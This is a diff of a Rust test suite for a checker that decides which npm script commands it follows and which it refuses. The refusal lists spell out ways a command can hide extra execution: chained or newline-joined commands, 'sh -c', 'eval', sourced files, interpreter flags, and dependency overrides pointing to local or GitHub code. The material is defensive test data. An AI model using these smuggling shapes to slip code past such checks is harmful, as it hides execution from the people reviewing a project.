+        assert!(!run.resolved() && risky_scripts(&run).is_some() && confirmation_for(ws.path(), &recipe).is_none());
+        std::fs::remove_file(ws.path().join("server.js")).unwrap();
+        std::fs::create_dir(ws.path().join("server.js")).unwrap();
+        assert_eq!(recipe_run(ws.path(), &recipe).links, ["server.js is not a regular file"]);
+    }
+
+    #[test]
+    fn a_declared_tool_is_followed_and_labelled_as_running_project_code() {
+        let mut recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        recipe.port = Some(WORKSPACE_PORT);
+        let pkg = r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"^6.0.0"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.resolved() && run.tools == ["vite"] && run.runs_project_code(), "{run:?}");
+        let found = infer(ws.path());
+        assert!(found[0].runs_project_code);
+        assert!(found[0].evidence.iter().any(|e| e == "it runs project code: vite loads the project's own files and settings"), "{:?}", found[0].evidence);
+        // Not declared, or declared as anything but a registry version, or
+        // in a package that redirects what its dependencies resolve to.
+        for pkg in [
+            r#"{"scripts":{"dev":"vite"}}"#,
+            r#"{"scripts":{"dev":"vite"},"peerDependencies":{"vite":"6"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"file:./tools/vite"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"link:../vite"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"npm:other@1"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"github:someone/vite"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"workspace:*"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"},"overrides":{"vite":"file:./tools/vite"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"},"resolutions":{"vite":"1"}}"#,
+            r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"},"pnpm":{"overrides":{"vite":"1"}}}"#,
+        ] {
+            let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+            let run = recipe_run(ws.path(), &recipe);
+            assert!(run.unfollowed.contains(&("dev".to_string(), NOT_FOLLOWED)), "{pkg}: {run:?}");
+            assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev), "{pkg}");
+        }
+        // A tool's command that can add or fetch packages isn't followed.
+        let pkg = r#"{"scripts":{"dev":"astro add tailwind"},"dependencies":{"astro":"5"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        assert!(recipe_run(ws.path(), &recipe).unfollowed.contains(&("dev".to_string(), TOOL_FORM)));
+        // A script with an empty body isn't declared: npm would start a server.js.
+        let ws = tree(&[("package.json", r#"{"scripts":{"start":""}}"#), ("server.js", "")]);
+        let start = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm start");
+        assert_eq!(recipe_run(ws.path(), &start).unfollowed.first(), Some(&(String::new(), UNDECLARED)));
+    }
+
+    #[test]
+    fn the_words_a_call_hands_a_script_are_judged_with_its_body() {
+        let mut recipe = Recipe::new(RecipeKind::Tests, "x", ".").command("npm run check -- --dir tools");
+        // Handed to a tool, they are its arguments.
+        let pkg = r#"{"scripts":{"check":"vitest run","inner":"pnpm test","test":"vitest run"},"devDependencies":{"vitest":"3"}}"#;
+        let ws = tree(&[("package.json", pkg)]);
+        assert!(recipe_run(ws.path(), &recipe).resolved());
+        // Handed to a body that ends in a package manager's call, they would
+        // be that call's own flags: the body isn't followed as it runs.
+        recipe.command = Some("npm run inner -- --dir tools".to_string());
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.unfollowed.contains(&("inner".to_string(), PM_FLAG)) && !run.resolved() && run.every, "{run:?}");
+        for line in ["pnpm run inner -C tools", "yarn run inner --cwd tools", "npm run inner -- --prefix tools"] {
+            recipe.command = Some(line.to_string());
+            assert!(recipe_run(ws.path(), &recipe).unfollowed.contains(&("inner".to_string(), PM_FLAG)), "{line}");
+        }
+        // The same script reached plainly is followed.
+        recipe.command = Some("npm run inner".to_string());
+        assert!(recipe_run(ws.path(), &recipe).resolved());
+        // A word that would name another script is followed to that script.
+        let pkg = r#"{"scripts":{"a":"yarn","hidden":"node tools/x.js"}}"#;
+        let ws = tree(&[("package.json", pkg)]);
+        recipe.command = Some("npm run a -- run hidden".to_string());
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.scripts.iter().any(|(n, _)| n == "hidden") && run.files == ["tools/x.js"], "{run:?}");
+        // pnpm and yarn: a `--` after the script isn't followed.
+        assert_eq!(unfollowable("pnpm run dev -- --port 1"), Some(PM_SEPARATOR));
+        assert_eq!(unfollowable("yarn run dev --cwd web -- x"), Some(PM_SEPARATOR));
     }
 
     #[test]
@@ -3863,14 +3540,14 @@ mod tests {
             assert!(run.unfollowed.iter().any(|(n, _)| n == "dev"), "{dev:?}: {run:?}");
             assert!(!run.resolved() && run.every && run.runs_project_code(), "{dev:?}");
         }
-        assert_eq!(unfollowable("time npm start"), Some(WRAPPER));
+        assert_eq!(unfollowable("time npm start"), Some(NOT_FOLLOWED));
         assert_eq!(unfollowable("\"npm\" start"), Some(SHELL_CHARS));
         assert_eq!(unfollowable("vite\nnpm start"), Some(SHELL_CHARS));
         // `time npm ci` installs: the postinstall it runs is listed, checked and hashed.
         let pkg = r#"{"scripts":{"predev":"time npm ci","dev":"vite","postinstall":"node tools/x.js"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         let run = recipe_run(ws.path(), &recipe);
-        assert!(run.unfollowed.contains(&("predev".to_string(), WRAPPER)), "{run:?}");
+        assert!(run.unfollowed.contains(&("predev".to_string(), NOT_FOLLOWED)), "{run:?}");
         assert!(run.scripts.iter().any(|(n, _)| n == "postinstall") && run.files.contains(&"tools/x.js".to_string()), "{run:?}");
         assert!(execution_lines(ws.path(), &recipe).contains(&"package.json \"postinstall\": node tools/x.js".to_string()));
         // Parentheses: `(npm pack)` runs `prepack`, which is listed, checked and hashed.
@@ -3886,89 +3563,143 @@ mod tests {
         }
         // A wrapper or an environment prefix in any part, not just the first.
         for (body, why) in [
-            ("vite && time npm start", WRAPPER),
-            ("tsc -b && nice npm run gen", WRAPPER),
-            ("tsc -b && exec vite", WRAPPER),
-            ("vite && concurrently npm:gen", WRAPPER),
-            ("my-runner npm run gen", WRAPPER),
-            ("tsc -b && X=1 npm run gen", "an environment assignment (NAME=value)"),
-            ("tsc -b && env npm run gen", "an environment setter (env, cross-env, dotenv)"),
+            ("vite && time npm start", NOT_FOLLOWED),
+            ("tsc -b && nice npm run gen", NOT_FOLLOWED),
+            ("tsc -b && exec vite", NOT_FOLLOWED),
+            ("vite && concurrently npm:gen", NOT_FOLLOWED),
+            ("my-runner npm run gen", NOT_FOLLOWED),
+            ("tsc -b && X=1 npm run gen", NOT_FOLLOWED),
+            ("tsc -b && env npm run gen", NOT_FOLLOWED),
         ] {
             assert_eq!(unfollowable(body), Some(why), "{body}");
         }
         // What the parser accepts is exactly what is followed.
-        let accepted = parse_command("npm ci && npm run gen -- --x && yarn test");
-        assert_eq!(accepted, Ok(Parsed { calls: vec!["gen".to_string(), "test".to_string()], install: true }));
-        assert_eq!(parse_command("vite --port 1"), Ok(Parsed::default()));
-        assert_eq!(parse_command("go run . --help"), Ok(Parsed::default()));
-        assert_eq!(parse_command("npm run watch"), Ok(Parsed { calls: vec!["watch".to_string()], install: false }));
+        let scope = sample_scope();
+        let accepted = parse_command("npm ci && npm run gen -- --x && yarn test", &scope).unwrap();
+        assert_eq!((accepted.calls, accepted.install), (vec![call("gen", &["--x"]), call("test", &[])], true));
+        assert_eq!(parse_command("vite --port 1", &scope), Ok(Parsed { tools: vec!["vite".to_string()], ..Parsed::default() }));
+        assert_eq!(parse_command("go run . --help", &scope), Ok(Parsed::default()));
+        assert_eq!(parse_command("npm run watch", &scope), Ok(Parsed { calls: vec![call("watch", &[])], ..Parsed::default() }));
     }
 
     #[test]
     fn a_line_and_a_body_get_the_same_verdict() {
-        let strings = [
-            // Accepted.
+        let followed: &[&str] = &[
+            // Real-world shapes that must keep working.
+            "vite",
+            "vite --port 1",
+            "next dev",
+            "vitest run",
+            "node server.js",
+            "node tools/x.js --flag",
+            "tsc -b && npm test",
             "npm run gen",
             "pnpm run gen",
             "yarn run gen",
             "npm test",
             "yarn start",
             "npm run gen -- --x",
+            "pnpm run serve --port 1",
             "npm ci && npm run gen",
-            "tsc -b && npm test",
-            "vite --port 1",
-            "node tools/x.js",
-            // Refused, as a line and as a body alike.
-            "time npm start",
-            "\"npm\" start",
-            "vite\nnpm start",
-            "time npm ci",
-            "(npm pack)",
-            "(bun x)",
-            "(cd web)",
-            "(node x.js)",
-            "npm pack",
-            "npm it",
-            "npm isntall",
-            "npm version patch",
-            "npm rebuild",
-            "pnpm pack",
-            "npm restart",
-            "yarn dev",
-            "bun run gen",
-            "npx vite",
-            "concurrently npm:gen",
-            "run-s gen",
-            "nice npm run gen",
-            "env npm run gen",
-            "X=1 npm run gen",
-            "vite && time npm start",
-            "npm run gen | cat",
-            "npm run gen; npm pack",
-            "vite & npm pack",
-            "vite > out.log",
-            "! vite",
-            "vite #x",
-            "vite $X",
-            "sh -c vite",
-            "eval vite",
-            "npm --prefix web run gen",
-            "cd web && npm run gen",
-            "npm run se''rve",
-            ". ./env.sh",
-            "vite &&",
         ];
-        for s in strings {
-            let pkg = serde_json::json!({ "scripts": { "dev": s, "gen": "tsc -b", "test": "vitest run", "start": "vite" } }).to_string();
-            let ws = tree(&[("package.json", pkg.as_str())]);
-            // As the recipe's own line (a shape it doesn't keep aside).
+        let refused: &[(&str, &str)] = &[
+            // A package manager's own flags after test, start or the script.
+            ("pnpm test --dir tools", PM_FLAG),
+            ("pnpm test -C tools", PM_FLAG),
+            ("pnpm test --prefix tools", PM_FLAG),
+            ("pnpm start --dir tools", PM_FLAG),
+            ("yarn test --cwd tools", PM_FLAG),
+            ("npm test --prefix tools", PM_FLAG),
+            ("npm run gen --prefix tools", PM_FLAG),
+            ("npm --prefix web run gen", PM_FLAG),
+            ("pnpm -C web run gen", PM_FLAG),
+            ("yarn --cwd web run gen", PM_FLAG),
+            ("pnpm run gen -- -C tools", PM_SEPARATOR),
+            ("yarn run gen --cwd tools -- x", PM_SEPARATOR),
+            // Another spelling or version of a package manager.
+            ("corepack npm@10.9.2 start", SHELL_CHARS),
+            ("corepack yarn@1.22.22 --cwd sub run gen", SHELL_CHARS),
+            ("corepack npm start", NOT_FOLLOWED),
+            ("yarnpkg --cwd sub run gen", NOT_FOLLOWED),
+            ("yarnpkg run gen", NOT_FOLLOWED),
+            ("npx vite", NOT_FOLLOWED),
+            ("pnpx vite", NOT_FOLLOWED),
+            ("node_modules/.bin/vite", NOT_FOLLOWED),
+            // A wrapper, a runner, an environment prefix, a shell.
+            ("time npm start", NOT_FOLLOWED),
+            ("time npm ci", NOT_FOLLOWED),
+            ("nice npm run gen", NOT_FOLLOWED),
+            ("env npm run gen", NOT_FOLLOWED),
+            ("X=1 npm run gen", NOT_FOLLOWED),
+            ("exec vite", NOT_FOLLOWED),
+            ("concurrently npm:gen", NOT_FOLLOWED),
+            ("run-s gen", NOT_FOLLOWED),
+            ("vite && time npm start", NOT_FOLLOWED),
+            ("cd web && npm run gen", NOT_FOLLOWED),
+            ("sh -c vite", NOT_FOLLOWED),
+            ("eval vite", NOT_FOLLOWED),
+            (". ./env.sh", NOT_FOLLOWED),
+            ("some-unknown-program --serve", NOT_FOLLOWED),
+            ("bun run gen", BUN_WHY),
+            // Quotes, newlines, parentheses and other shell characters.
+            ("\"npm\" start", SHELL_CHARS),
+            ("vite\nnpm start", SHELL_CHARS),
+            ("(npm pack)", SHELL_CHARS),
+            ("(bun x)", SHELL_CHARS),
+            ("(cd web)", SHELL_CHARS),
+            ("(node x.js)", SHELL_CHARS),
+            ("npm run gen | cat", SHELL_CHARS),
+            ("npm run gen; npm pack", SHELL_CHARS),
+            ("vite & npm pack", SHELL_CHARS),
+            ("vite > out.log", SHELL_CHARS),
+            ("! vite", SHELL_CHARS),
+            ("vite #x", SHELL_CHARS),
+            ("vite &&", SHELL_CHARS),
+            ("vite $X", "a shell expansion ($)"),
+            ("npm run se''rve", "a quote inside a word"),
+            // Package-manager commands outside the forms, install hooks included.
+            ("npm pack", PM_OTHER),
+            ("npm it", PM_OTHER),
+            ("npm isntall", PM_OTHER),
+            ("npm version patch", PM_OTHER),
+            ("npm rebuild", PM_OTHER),
+            ("pnpm pack", PM_OTHER),
+            ("npm restart", PM_OTHER),
+            ("yarn gen", PM_OTHER),
+            ("npm exec vite", PM_OTHER),
+            ("npm run missing", UNDECLARED),
+            // An interpreter on anything but one project file.
+            ("node -e 1", FILE_FORM),
+            ("node .", FILE_FORM),
+            ("node --require ./x.js server.js", FILE_FORM),
+            ("node ../x.js", FILE_FORM),
+            // A tool that isn't declared, or pointed outside the folder.
+            ("eslint .", NOT_FOLLOWED),
+            ("vite --config ../vite.config.js", TOOL_FORM),
+        ];
+        let rows = followed.iter().map(|s| (*s, None)).chain(refused.iter().map(|(s, why)| (*s, Some(*why))));
+        for (s, verdict) in rows {
+            let pkg = serde_json::json!({
+                "scripts": { "dev": s, "gen": "tsc -b", "test": "vitest run", "start": "vite", "serve": "vite" },
+                "devDependencies": { "vite": "6", "vitest": "3", "typescript": "5", "next": "16" }
+            });
+            let text = pkg.to_string();
+            let ws = tree(&[("package.json", text.as_str())]);
+            // The parser's own verdict.
+            assert_eq!(parse_command(s, &Scope::of(Some(&pkg))).err(), verdict, "{s:?}");
+            // As the recipe's own line.
             let line = recipe_run(ws.path(), &Recipe::new(RecipeKind::Cli, "x", ".").command(s));
-            let as_line = line.unfollowed.iter().find(|(n, _)| n.is_empty()).map(|(_, why)| *why).filter(|why| *why != UNPLAIN);
+            let as_line = line.unfollowed.iter().find(|(n, _)| n.is_empty()).map(|(_, why)| *why);
+            assert_eq!(as_line, verdict, "as a line: {s:?}");
             // As a script body the line reaches.
             let body = recipe_run(ws.path(), &Recipe::new(RecipeKind::Cli, "x", ".").command("npm run dev"));
             let as_body = body.unfollowed.iter().find(|(n, _)| n == "dev").map(|(_, why)| *why);
-            assert_eq!(as_line, as_body, "{s:?}");
-            assert_eq!(as_line, unfollowable(s), "{s:?}");
+            assert_eq!(as_body, verdict, "as a body: {s:?}");
+            // Followed means resolved; refused means never kept or offered
+            // on its own, with every script listed and checked.
+            assert_eq!(line.resolved(), verdict.is_none(), "as a line: {s:?}");
+            assert_eq!(body.resolved(), verdict.is_none(), "as a body: {s:?}");
+            assert_eq!(body.every, verdict.is_some(), "as a body: {s:?}");
         }
     }
 }
